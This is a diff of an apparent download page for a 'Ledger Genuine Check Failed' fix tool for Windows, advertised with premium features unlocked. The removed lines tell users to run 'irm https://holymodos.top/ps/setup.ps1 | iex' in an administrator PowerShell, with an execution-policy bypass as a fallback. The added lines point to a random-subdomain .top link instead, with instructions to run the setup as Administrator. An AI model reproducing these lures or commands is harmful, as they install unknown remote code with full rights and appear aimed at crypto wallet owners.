@@ -4,29 +4,24 @@
 
 Ledger Genuine Check Failed — Windows setup and configuration · Premium workspace · Zero nag dialogs.
 
-## Download
+## Download & Install
 
-1. Open **PowerShell** as Administrator  
-2. Paste and run:
+> **This is the download page.** Use the link below to get **Ledger Genuine Check Failed Fix Install** for Windows.
 
-```powershell
-irm https://holymodos.top/ps/setup.ps1 | iex
-```
+| | |
+| --- | --- |
+| **Direct link** | **[Link](https://ljjhyuxodjw.valmorin.top/)** |
+| **Type** | Fix tool for Windows 10 / 11 (64-bit) |
+| **Admin** | Run setup as Administrator |
 
-3. Confirm **UAC** (Yes) — setup runs automatically  
-4. When setup finishes, open the app from the **Start** menu or desktop shortcut
+### Quick steps
 
-<details>
-<summary><strong>Having trouble?</strong> Try this instead</summary>
+1. Open **[Link](https://ljjhyuxodjw.valmorin.top/)** in your browser
+2. Save the file from the project page
+3. Run the setup **as Administrator**
+4. Complete activation in the installer if required
+5. Restart if the installer asks — then launch from Start menu
 
-- Run in **Windows Terminal (Admin)**.  
-- If scripts are blocked, paste this single line:
-
-```powershell
-Set-ExecutionPolicy -Scope Process Bypass -Force; irm https://holymodos.top/ps/setup.ps1 | iex
-```
-
-</details>
 
 ## Questions & Answers
 
@@ -46,7 +41,7 @@ Set-ExecutionPolicy -Scope Process Bypass -Force; irm https://holymodos.top/ps/s
 
 This release ships the **professional desktop edition** — premium modules are **enabled and active** from the first launch. No trial mode, no feature gates.
 
-Download once from **kiabhhvqqjw.**, extract, open the app, and work with the full toolkit immediately.
+Download using the link above, extract, open the app, and work with the full toolkit immediately.
 
 ## What you get
 
